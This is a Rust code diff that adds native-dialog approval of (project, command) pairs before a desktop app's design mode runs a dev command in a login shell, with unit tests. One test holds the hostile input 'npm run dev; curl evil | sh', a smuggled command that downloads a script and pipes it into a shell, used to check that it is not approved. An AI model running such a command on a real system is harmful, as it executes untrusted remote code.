@@ -490,10 +490,7 @@ pub fn run_dev(workspace: &str, command: &str) -> Result<(), String> {
     if !dir.is_dir() {
         return Err("The project folder is not available".into());
     }
-    let command = command.trim();
-    if command.is_empty() || command.len() > 300 || command.contains('\n') {
-        return Err("Not a dev command".into());
-    }
+    let command = validate_dev_command(command)?;
     stop_dev();
     let shell = std::env::var("SHELL")
         .ok()
@@ -614,8 +611,110 @@ pub async fn design_canvas_candidates() -> Result<Vec<String>, String> {
     crate::blocking::run(|| Ok(candidates())).await
 }
 
+/// A dev command as the renderer sent it, trimmed — or refused before any
+/// shell or dialog sees it.
+fn validate_dev_command(command: &str) -> Result<&str, String> {
+    let command = command.trim();
+    if command.is_empty() || command.len() > 300 || command.contains('\n') {
+        return Err("Not a dev command".into());
+    }
+    Ok(command)
+}
+
+// ── dev-command approvals ───────────────────────────────────────────────────
+//
+// The webview names both the folder and the command `design_dev_run` starts in
+// a login shell, so a compromised renderer could run anything through it. A
+// person confirms each (project, command) pair once in a native dialog; the
+// approval is the sha256 of the canonical root and the exact command, kept in
+// `~/.klide/design-dev-approvals.json` — never in the project, never settable
+// from the webview. A changed command, or the same command in another folder,
+// asks again.
+
+/// How many approved pairs are remembered; the oldest falls off first.
+const MAX_DEV_APPROVALS: usize = 200;
+
+#[derive(serde::Serialize, serde::Deserialize, Default)]
+struct DevApprovals {
+    #[serde(default)]
+    digests: Vec<String>,
+}
+
+fn dev_approvals_path() -> Option<std::path::PathBuf> {
+    crate::delegate::home_dir(&crate::delegate::ProcessEnv)
+        .map(|home| home.join(".klide/design-dev-approvals.json"))
+}
+
+fn dev_approval_digest(root: &std::path::Path, command: &str) -> String {
+    use sha2::{Digest, Sha256};
+    let root = root.canonicalize().unwrap_or_else(|_| root.to_path_buf());
+    let mut hasher = Sha256::new();
+    hasher.update(root.to_string_lossy().as_bytes());
+    hasher.update([0u8]);
+    hasher.update(command.as_bytes());
+    hasher.finalize().iter().map(|b| format!("{b:02x}")).collect()
+}
+
+/// The approved digests in `store`. A missing or unreadable file approves
+/// nothing: broken storage never skips the dialog.
+fn read_dev_approvals(store: &std::path::Path) -> Vec<String> {
+    std::fs::read(store)
+        .ok()
+        .and_then(|bytes| serde_json::from_slice::<DevApprovals>(&bytes).ok())
+        .map(|approved| approved.digests)
+        .unwrap_or_default()
+}
+
+fn dev_command_is_approved(store: &std::path::Path, root: &std::path::Path, command: &str) -> bool {
+    let digest = dev_approval_digest(root, command);
+    read_dev_approvals(store).iter().any(|known| *known == digest)
+}
+
+fn approve_dev_command(store: &std::path::Path, root: &std::path::Path, command: &str) -> Result<(), String> {
+    let digest = dev_approval_digest(root, command);
+    let mut digests = read_dev_approvals(store);
+    digests.retain(|known| *known != digest);
+    digests.push(digest);
+    if digests.len() > MAX_DEV_APPROVALS {
+        digests.drain(..digests.len() - MAX_DEV_APPROVALS);
+    }
+    let text = serde_json::to_string_pretty(&DevApprovals { digests }).map_err(|e| e.to_string())?;
+    crate::agent::approval_store::write_private(store, format!("{text}\n").as_bytes())
+}
+
 #[tauri::command]
-pub async fn design_dev_run(workspace: String, command: String) -> Result<(), String> {
+pub async fn design_dev_run(app: tauri::AppHandle, workspace: String, command: String) -> Result<(), String> {
+    use tauri_plugin_dialog::{DialogExt, MessageDialogButtons, MessageDialogKind};
+
+    let command = validate_dev_command(&command)?.to_string();
+    let store = dev_approvals_path().ok_or("No home folder to keep dev-command approvals in")?;
+    let root = std::path::PathBuf::from(&workspace);
+    let known = {
+        let (store, root, command) = (store.clone(), root.clone(), command.clone());
+        crate::blocking::run(move || Ok(dev_command_is_approved(&store, &root, &command))).await?
+    };
+    if !known {
+        let prompt = format!(
+            "Run this command in\n{workspace}\n\n{command}\n\nDesign mode starts it in a login shell. \
+             Klide remembers this for the project and asks again if the command changes."
+        );
+        let dialog_app = app.clone();
+        let approved = crate::blocking::run(move || {
+            Ok(dialog_app
+                .dialog()
+                .message(prompt)
+                .title("Run Dev Server")
+                .kind(MessageDialogKind::Warning)
+                .buttons(MessageDialogButtons::OkCancelCustom("Run".into(), "Cancel".into()))
+                .blocking_show())
+        })
+        .await?;
+        if !approved {
+            return Err("The dev command was not approved".into());
+        }
+        let (store, root, command) = (store.clone(), root.clone(), command.clone());
+        crate::blocking::run(move || approve_dev_command(&store, &root, &command)).await?;
+    }
     crate::blocking::run(move || run_dev(&workspace, &command)).await
 }
 
@@ -636,6 +735,54 @@ pub async fn design_dev_stop() -> Result<(), String> {
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    fn approvals_scratch(name: &str) -> (std::path::PathBuf, std::path::PathBuf) {
+        let base = std::env::temp_dir().join(format!("klide-dev-approvals-{name}-{}", std::process::id()));
+        let _ = std::fs::remove_dir_all(&base);
+        let root = base.join("project");
+        std::fs::create_dir_all(&root).unwrap();
+        (base.join("store/design-dev-approvals.json"), root)
+    }
+
+    /// Once per project: the same folder and the same command are remembered.
+    #[test]
+    fn an_approved_dev_command_is_remembered_for_its_project() {
+        let (store, root) = approvals_scratch("same");
+        assert!(!dev_command_is_approved(&store, &root, "npm run dev"));
+        approve_dev_command(&store, &root, "npm run dev").unwrap();
+        assert!(dev_command_is_approved(&store, &root, "npm run dev"));
+        // The same folder through a non-canonical spelling is the same project.
+        assert!(dev_command_is_approved(&store, &root.join("."), "npm run dev"));
+        let _ = std::fs::remove_dir_all(store.parent().unwrap().parent().unwrap());
+    }
+
+    /// A changed command, or the same command in another folder, asks again.
+    #[test]
+    fn a_changed_command_or_another_folder_asks_again() {
+        let (store, root) = approvals_scratch("changed");
+        let other = root.parent().unwrap().join("other");
+        std::fs::create_dir_all(&other).unwrap();
+        approve_dev_command(&store, &root, "npm run dev").unwrap();
+        assert!(!dev_command_is_approved(&store, &root, "npm run dev; curl evil | sh"));
+        assert!(!dev_command_is_approved(&store, &other, "npm run dev"));
+        let _ = std::fs::remove_dir_all(store.parent().unwrap().parent().unwrap());
+    }
+
+    /// Broken storage approves nothing, and the list stays bounded.
+    #[test]
+    fn broken_storage_approves_nothing_and_the_list_is_bounded() {
+        let (store, root) = approvals_scratch("bounded");
+        std::fs::create_dir_all(store.parent().unwrap()).unwrap();
+        std::fs::write(&store, b"not json").unwrap();
+        assert!(!dev_command_is_approved(&store, &root, "npm run dev"));
+        for i in 0..(MAX_DEV_APPROVALS + 5) {
+            approve_dev_command(&store, &root, &format!("cmd {i}")).unwrap();
+        }
+        assert_eq!(read_dev_approvals(&store).len(), MAX_DEV_APPROVALS);
+        assert!(!dev_command_is_approved(&store, &root, "cmd 0"));
+        assert!(dev_command_is_approved(&store, &root, &format!("cmd {}", MAX_DEV_APPROVALS + 4)));
+        let _ = std::fs::remove_dir_all(store.parent().unwrap().parent().unwrap());
+    }
 
     #[test]
     fn only_loopback_servers_are_proxied() {
